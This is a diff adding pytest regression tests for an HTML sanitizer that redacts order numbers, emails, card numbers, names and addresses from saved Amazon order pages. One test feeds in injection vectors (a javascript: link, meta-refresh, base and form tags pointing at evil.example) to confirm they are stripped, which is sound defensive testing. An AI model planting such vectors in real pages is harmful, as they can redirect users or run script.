@@ -451,10 +451,35 @@ def test_cross_file_deterministic_sanitization_and_full_canary_redaction(tmp_pat
     items = soup.find_all("div", class_="yohtmlc-item")
     assert [el.get("data-asin") for el in items] == ["B000SYN001", "B000SYN002"]
 
-    # Summary table intact
+    # Verify exact address placeholders in their semantic containers (no "Sample Sample City" mangling!)
+    addr_ul = soup.find("ul", class_="displayAddressUL")
+    assert addr_ul is not None
+    assert addr_ul.find("li", class_="displayAddressFullName").get_text(strip=True) == "Sample Customer"
+    assert addr_ul.find("li", class_="displayAddressAddressLine1").get_text(strip=True) == "100 Sample St"
+    assert addr_ul.find("li", class_="displayAddressAddressLine2").get_text(strip=True) == "Unit 1"
+    assert (
+        addr_ul.find("li", class_="displayAddressCityStateOrRegionPostalCode").get_text(strip=True)
+        == "Sample City, ST 00000"
+    )
+    assert addr_ul.find("li", class_="displayAddressPhoneNumber").get_text(strip=True) == "[REDACTED_PHONE]"
+    assert "Sample Sample City" not in out_order
+    assert "Sample Sample City" not in out_invoice
+
+    # Summary table intact with exact monetary rows in semantic <td> cells
     summary_table = soup.find("table", class_="summary-table")
     assert summary_table is not None
-    assert len(summary_table.find_all("tr")) == 6
+    rows = {
+        tr.find_all("td")[0].get_text(strip=True): tr.find_all("td")[1].get_text(strip=True)
+        for tr in summary_table.find_all("tr")
+    }
+    assert rows == {
+        "Item(s) Subtotal:": "$45.99",
+        "Promotional Credit:": "-$5.00",
+        "Subscribe & Save:": "($2.00)",
+        "Estimated tax to be collected:": "$3.28",
+        "Grand Total:": "$44.27",
+        "Refund Issued:": "+$12.50",
+    }
 
     # Printable invoice table intact
     inv_soup = BeautifulSoup(out_invoice, "html.parser")
@@ -650,7 +675,7 @@ def test_refuses_symlink_overwrite_of_input_file(tmp_path: Path) -> None:
     src.write_text("<html><body><p>Order 114-3941689-8772232</p></body></html>", encoding="utf-8")
     (out_dir / "order.html").symlink_to(src)
 
-    with pytest.raises(UnsafeOutputPathError, match="in place"):
+    with pytest.raises(UnsafeOutputPathError, match="symlink|in place"):
         sanitize_files([src], out_dir=out_dir)
 
 
@@ -884,6 +909,370 @@ def test_cli_fail_closed_audit_exits_nonzero_with_redacted_stderr(tmp_path: Path
     assert proc.returncode != 0
     assert "audit error [residual_email]" in proc.stderr
     assert "input#1" in proc.stderr
+    assert proc.stderr.count("line 1") == 1
     assert "secret@private.example" not in proc.stderr
     assert "114-3941689-8772232" not in proc.stderr
     assert not out_dir.exists()
+
+
+# ---------------------------------------------------------------------------
+# Round 1 Hardening Regression Tests (Privacy, Fidelity, Audit, Path Safety)
+# ---------------------------------------------------------------------------
+
+
+def test_output_filenames_sanitize_raw_order_ids_and_emails(tmp_path: Path) -> None:
+    in_dir = tmp_path / "raw"
+    out_dir = tmp_path / "out"
+    in_dir.mkdir()
+
+    f1 = in_dir / "Amazon.com - Order 114-3941689-8772232.html"
+    f2 = in_dir / "morgan.canary@private.example.html"
+    f1.write_text("<html><body><p>Order 114-3941689-8772232</p></body></html>", encoding="utf-8")
+    f2.write_text("<html><body><p>Order 114-3941689-8772232</p></body></html>", encoding="utf-8")
+
+    res = sanitize_files([f1, f2], out_dir=out_dir)
+    out_names = [item.output_path.name for item in res.files]
+
+    assert out_names[0] == "Amazon.com - Order 111-0000001-0000001.html"
+    assert "114-3941689-8772232" not in out_names[0]
+    assert "morgan.canary@private.example" not in out_names[1]
+    assert out_names[1] == "page-002.html"
+
+
+def test_batch_filename_collisions_and_symlink_escape_to_git_repo(tmp_path: Path) -> None:
+    d_a = tmp_path / "a"
+    d_b = tmp_path / "b"
+    d_c = tmp_path / "c"
+    out_dir = tmp_path / "out"
+    for d in (d_a, d_b, d_c):
+        d.mkdir()
+
+    f_a = d_a / "order.html"
+    f_b = d_b / "order.html"
+    f_c = d_c / "order-2.html"
+    f_a.write_text("<html><body>Order 114-1111111-1111111</body></html>", encoding="utf-8")
+    f_b.write_text("<html><body>Order 114-2222222-2222222</body></html>", encoding="utf-8")
+    f_c.write_text("<html><body>Order 114-3333333-3333333</body></html>", encoding="utf-8")
+
+    res = sanitize_files([f_a, f_b, f_c], out_dir=out_dir)
+    assert [item.output_path.name for item in res.files] == [
+        "order.html",
+        "order-2.html",
+        "order-2-2.html",
+    ]
+    assert "111-0000001-0000001" in (out_dir / "order.html").read_text(encoding="utf-8")
+    assert "111-0000002-0000002" in (out_dir / "order-2.html").read_text(encoding="utf-8")
+    assert "111-0000003-0000003" in (out_dir / "order-2-2.html").read_text(encoding="utf-8")
+
+    # Symlink at destination pointing into a git repository must be refused
+    repo = tmp_path / "repo"
+    (repo / ".git").mkdir(parents=True)
+    tracked = repo / "tracked.html"
+    tracked.write_text("ORIGINAL_TRACKED", encoding="utf-8")
+
+    out_symlink = tmp_path / "out_sym"
+    out_symlink.mkdir()
+    (out_symlink / "order.html").symlink_to(tracked)
+    with pytest.raises(UnsafeOutputPathError, match="symlink"):
+        sanitize_files([f_a], out_dir=out_symlink)
+    assert tracked.read_text(encoding="utf-8") == "ORIGINAL_TRACKED"
+
+
+def test_preserves_signed_amounts_dates_promotions_and_hard_drive_titles() -> None:
+    html = """<!DOCTYPE html>
+    <html><body>
+      <p>Visa -1234.56 USD</p>
+      <p>Mastercard - 2026-03-05</p>
+      <p>Refund to Gift Card - 1234.99 USD</p>
+      <p>Gift Card -1250.00</p>
+      <p>Promotion ending in 2026</p>
+      <p>Visa **** 8912 2026-12-05 12:45 -$15.99</p>
+      <p>Seagate 2 TB Portable External Hard Drive</p>
+      <p>Get it by 10 PM. Place your order</p>
+      <p>Tracking ID provided by carrier</p>
+    </body></html>
+    """
+    doc = sanitize_html(html, options=SanitizeOptions(scrub_titles=False))
+    assert "Visa -1234.56 USD" in doc.html
+    assert "Mastercard - 2026-03-05" in doc.html
+    assert "Refund to Gift Card - 1234.99 USD" in doc.html
+    assert "Gift Card -1250.00" in doc.html
+    assert "Promotion ending in 2026" in doc.html
+    assert "Visa **** 4242 2026-12-05 12:45 -$15.99" in doc.html
+    assert "Seagate 2 TB Portable External Hard Drive" in doc.html
+    assert "Get it by 10 PM. Place your order" in doc.html
+    assert "Tracking ID provided by carrier" in doc.html
+
+
+def test_preserves_shipment_status_prices_and_nested_link_metadata() -> None:
+    html = """<!DOCTYPE html>
+    <html><body>
+      <div class="shipment">
+        <span>Ship to</span>
+        <span>Morgan Canary</span>
+        <span class="status">Delivered</span>
+        <span class="total">-$19.99</span>
+      </div>
+      <div class="item-title-row">
+        <span>Row Label</span>
+        <span class="price">$5.00</span>
+        <span>Qty: 2</span>
+      </div>
+      <div class="shipping-address-and-speed">Standard Shipping $5.99</div>
+      <a href="/dp/B012345678">
+        <span class="title">Thermal Wool Socks</span>
+        <span class="quantity">Qty: 3</span>
+        <span class="price">$14.99</span>
+      </a>
+      <div>Sold by: Demo Private Store | Qty: 2 | $19.99</div>
+      <div>2 of: Thermal Wool Socks - $14.99</div>
+    </body></html>
+    """
+    doc = sanitize_html(html)
+    soup = BeautifulSoup(doc.html, "html.parser")
+
+    assert soup.find("span", class_="status").get_text(strip=True) == "Delivered"
+    assert soup.find("span", class_="total").get_text(strip=True) == "-$19.99"
+    assert "Morgan Canary" not in doc.html
+
+    row = soup.find("div", class_="item-title-row")
+    assert "$5.00" in row.get_text(" ")
+    assert "Qty: 2" in row.get_text(" ")
+    assert "Standard Shipping $5.99" in doc.html
+
+    link = soup.find("a", href="/dp/B000SYN001")
+    assert link is not None
+    assert link.find("span", class_="title").get_text(strip=True) == "Sample Item 1"
+    assert link.find("span", class_="quantity").get_text(strip=True) == "Qty: 3"
+    assert link.find("span", class_="price").get_text(strip=True) == "$14.99"
+    assert "Thermal Wool Socks" not in doc.html
+
+    assert "Sold by: Sample Seller 1 | Qty: 2 | $19.99" in doc.html
+    assert "2 of: Sample Item 1 - $14.99" in doc.html
+
+
+def test_cross_node_split_values_and_flexible_redact_terms() -> None:
+    html = """<!DOCTYPE html>
+    <html><body>
+      <div class="p1">Visa ending in <span>8912</span></div>
+      <div class="p2"><span>Visa</span><span>****</span><span>8912</span></div>
+      <div class="p3"><span>Phone:</span><span>5558675309</span></div>
+      <div class="p4">Morgan\xa0Canary</div>
+      <div class="p5">Morgan\n   Canary</div>
+      <div class="p6">Morgan <b>Canary</b></div>
+      <a href="/shop/morgancanary?x=1">Store</a>
+      <p>PAN nbsp: 4111\xa01111\xa01111\xa08912 and en-dash: 4111\u20131111\u20131111\u20138912</p>
+    </body></html>
+    """
+    doc = sanitize_html(
+        html,
+        options=SanitizeOptions(extra_redact_terms=("Morgan Canary",)),
+    )
+    assert "8912" not in doc.html
+    assert "4242" in doc.html
+    assert "5558675309" not in doc.html
+    assert "[REDACTED_PHONE]" in doc.html
+    assert "morgan" not in doc.html.lower()
+    assert "canary" not in doc.html.lower()
+    assert "4111" not in doc.html
+    assert audit_sanitized_html(doc.html, extra_forbidden=("Morgan Canary",)) == ()
+
+    # Verify audit catches split redact terms and nbsp/en-dash PANs directly
+    assert any(
+        f.code == "residual_forbidden_term"
+        for f in audit_sanitized_html("<p>Morgan <b>Canary</b></p>", extra_forbidden=("Morgan Canary",))
+    )
+    assert any(
+        f.code == "residual_pan"
+        for f in audit_sanitized_html("<p>4111\xa01111\xa01111\xa08912</p>")
+    )
+    assert any(
+        f.code == "residual_pan"
+        for f in audit_sanitized_html("<p>4111\u20131111\u20131111\u20138912</p>")
+    )
+
+
+def test_two_pass_propagation_aria_label_and_popover_scrubbing(tmp_path: Path) -> None:
+    in_dir = tmp_path / "raw"
+    out_dir = tmp_path / "out"
+    in_dir.mkdir()
+
+    # File 1 has unlabeled popover + return heading BEFORE File 2 defines the address/product!
+    f1 = in_dir / "returns.html"
+    f2 = in_dir / "order.html"
+    f1.write_text(
+        """<!DOCTYPE html><html><body>
+          <h2>Return Private Medical Device Monitor XL</h2>
+          <div class="a-popover-preload"><span class="a-text-bold">Morgan Canary</span></div>
+        </body></html>""",
+        encoding="utf-8",
+    )
+    f2.write_text(
+        """<!DOCTYPE html><html><body>
+          <ul class="displayAddressUL">
+            <li class="displayAddressFullName">Morgan Canary</li>
+          </ul>
+          <a href="/dp/B08N5WRWNW" aria-label="Private Medical Device Monitor XL">Private Medical Device Monitor XL</a>
+          <div>Sold by: <a href="/gp/aag/main?seller=A123">Private Apothecary Co</a></div>
+          <div>Sold by: <span>Secondary Local Seller</span></div>
+        </body></html>""",
+        encoding="utf-8",
+    )
+
+    sanitize_files([f1, f2], out_dir=out_dir)
+    out1 = (out_dir / "returns.html").read_text(encoding="utf-8")
+    out2 = (out_dir / "order.html").read_text(encoding="utf-8")
+
+    assert "Private Medical Device Monitor XL" not in out1
+    assert "Return Sample Item 1" in out1
+    assert "Morgan Canary" not in out1
+    assert "Sample Customer" in out1
+    assert 'aria-label="Sample Item 1"' in out2
+    assert "Private Apothecary Co" not in out2
+    assert "Secondary Local Seller" not in out2
+    assert "Sample Seller 1" in out2
+    assert "Sample Seller 2" in out2
+
+
+def test_card_network_img_alt_preserved_and_non_ascii_names_scrubbed() -> None:
+    html = """<!DOCTYPE html>
+    <html><body>
+      <img alt="Visa" src="https://m.media-amazon.com/images/issuer-images/visa._CB1_.png">
+      <span>ending in 8912</span>
+      <img alt="Product Photo Secret" src="https://m.media-amazon.com/images/I/secret.jpg">
+      <p>Hello, Jos\u00e9 Garc\u00eda</p>
+      <p>San Jos\u00e9, CA 95112</p>
+    </body></html>
+    """
+    doc = sanitize_html(html)
+    soup = BeautifulSoup(doc.html, "html.parser")
+    imgs = soup.find_all("img")
+    assert imgs[0].get("alt") == "Visa"
+    assert imgs[0].get("data-card-network") == "visa"
+    assert not imgs[0].has_attr("src")
+    assert imgs[1].get("alt") == "Sample Image"
+    assert "Jos\u00e9" not in doc.html
+    assert "Garc\u00eda" not in doc.html
+    assert "95112" not in doc.html
+    assert "Hello, Sample Customer" in doc.html
+    assert "Sample City, ST 00000" in doc.html
+
+
+def test_alternate_titles_action_links_isbn10_and_javascript_book_title() -> None:
+    ctx = SanitizationContext()
+    d_order = sanitize_html(
+        '<html><body><a href="/dp/B012345678">Add to Cart</a><a href="/dp/B012345678">Socks</a>'
+        '<a href="/dp/B087654321">Add to Cart</a><a href="/dp/B087654321">Boots</a></body></html>',
+        context=ctx,
+    )
+    d_return = sanitize_html(
+        '<html><body><a href="/dp/B012345678">Socks XL</a></body></html>',
+        context=ctx,
+    )
+    d_invoice = sanitize_html(
+        "<html><body><table><tr><td>2 of: <i>Socks XL</i></td></tr></table></body></html>",
+        context=ctx,
+    )
+    assert "Sample Item 1" in d_order.html
+    assert "Sample Item 2" in d_order.html
+    assert "Sample Item 1" in d_return.html
+    assert "2 of: <i>Sample Item 1</i>" in d_invoice.html
+
+    # ISBN-10 in /dp/ link AND in body text, plus benign "JavaScript: The Good Parts" with --keep-titles
+    isbn_doc = sanitize_html(
+        '<html><body><a href="/dp/0316769487">JavaScript: The Good Parts</a>'
+        "<p>ISBN-10: 0316769487 and ref 0316769487</p></body></html>",
+        options=SanitizeOptions(scrub_titles=False),
+    )
+    assert "JavaScript: The Good Parts" in isbn_doc.html
+    assert "0316769487" not in isbn_doc.html
+    assert "/dp/B000SYN001" in isbn_doc.html
+
+
+def test_utf16_decoding_charset_normalization_and_high_order_counters(tmp_path: Path) -> None:
+    in_dir = tmp_path / "raw"
+    out_dir = tmp_path / "out"
+    in_dir.mkdir()
+
+    # UTF-16 BOM input with sensitive data must be decoded and fully scrubbed
+    utf16_html = (
+        '<!DOCTYPE html><html><head><meta charset="windows-1252"></head>'
+        "<body><p>Order 114-3941689-8772232, P01-5555555-6666666, "
+        "email user@private.example, card 4111-1111-1111-8912, \u00a318.75</p></body></html>"
+    )
+    f_utf16 = in_dir / "utf16.html"
+    f_utf16.write_bytes(utf16_html.encode("utf-16"))
+
+    res = sanitize_files([f_utf16], out_dir=out_dir)
+    raw_bytes = res.files[0].output_path.read_bytes()
+    reparsed = BeautifulSoup(raw_bytes, "html.parser")
+    assert reparsed.find("meta", attrs={"charset": "utf-8"}) is not None
+    assert "£18.75" in reparsed.get_text()
+    assert "111-0000001-0000001" in reparsed.get_text()
+    assert "P01-0000001-0000001" in reparsed.get_text()
+    assert "user@private.example" not in reparsed.get_text()
+    assert "4111" not in reparsed.get_text()
+
+    # Binary/NUL garbage fails closed
+    f_bin = in_dir / "corrupt.html"
+    f_bin.write_bytes(b"\x00\x01\x02\x00not valid html\x00")
+    with pytest.raises(Exception, match="NUL|decode"):
+        sanitize_files([f_bin], out_dir=tmp_path / "out_bin")
+
+    # 10,000th order ID counter boundary
+    ctx = SanitizationContext()
+    ctx._prefix_order_counters["111"] = 9999
+    doc_10k = sanitize_html("<p>Order 114-9999999-1234567</p>", context=ctx)
+    assert "111-0010000-0010000" in doc_10k.html
+    assert audit_sanitized_html(doc_10k.html, context=ctx) == ()
+
+
+def test_active_payload_vectors_and_non_strict_batch_findings(tmp_path: Path) -> None:
+    # SVG/Math/Meta-refresh/Base/entity-encoded javascript:
+    tricky = """<!DOCTYPE html>
+    <html><head>
+      <base href="https://evil.example/">
+      <meta http-equiv="refresh" content="0;url=https://evil.example/?s=CANARY">
+      <meta http-equiv="Content-Type" content="text/html; charset=windows-1252">
+    </head><body>
+      <a href="&#106;avascript:alert('CANARY_ENT')">Click</a>
+      <a href="order-details?orderID=114-3941689-8772232">Relative</a>
+      <svg><use xlink:href="https://evil.example/#CANARY_SVG"></use></svg>
+      <form formaction="https://evil.example/CANARY_FORM"><button>Go</button></form>
+    </body></html>
+    """
+    doc = sanitize_html(tricky)
+    assert "CANARY" not in doc.html
+    assert "javascript:" not in doc.html.lower()
+    assert 'href="order-details"' in doc.html
+    assert '<meta charset="utf-8"/>' in doc.html
+
+    # strict_audit=False returns findings on BatchSanitizationResult instead of discarding them
+    in_dir = tmp_path / "raw"
+    out_dir = tmp_path / "out"
+    in_dir.mkdir()
+    src = in_dir / "page.html"
+    src.write_text("<html><body><p>Order 114-3941689-8772232</p></body></html>", encoding="utf-8")
+    fake_finding = AuditFinding(
+        code="residual_email",
+        message="Residual email address detected near line 1 [REDACTED]",
+        line=1,
+        filename="input#1",
+    )
+    with patch("amazon_orders.sanitize.sanitizer.audit_sanitized_html", return_value=(fake_finding,)):
+        res = sanitize_files(
+            [src],
+            out_dir=out_dir,
+            options=SanitizeOptions(strict_audit=False),
+        )
+    assert res.findings == (fake_finding,)
+
+    # Missing file diagnostic never echoes raw input path
+    with pytest.raises(FileNotFoundError) as exc_info:
+        sanitize_files(
+            [tmp_path / "secret-114-3941689-8772232-user@private.example.html"],
+            out_dir=tmp_path / "out2",
+        )
+    assert "input#1" in str(exc_info.value)
+    assert "114-3941689-8772232" not in str(exc_info.value)
+    assert "user@private.example" not in str(exc_info.value)
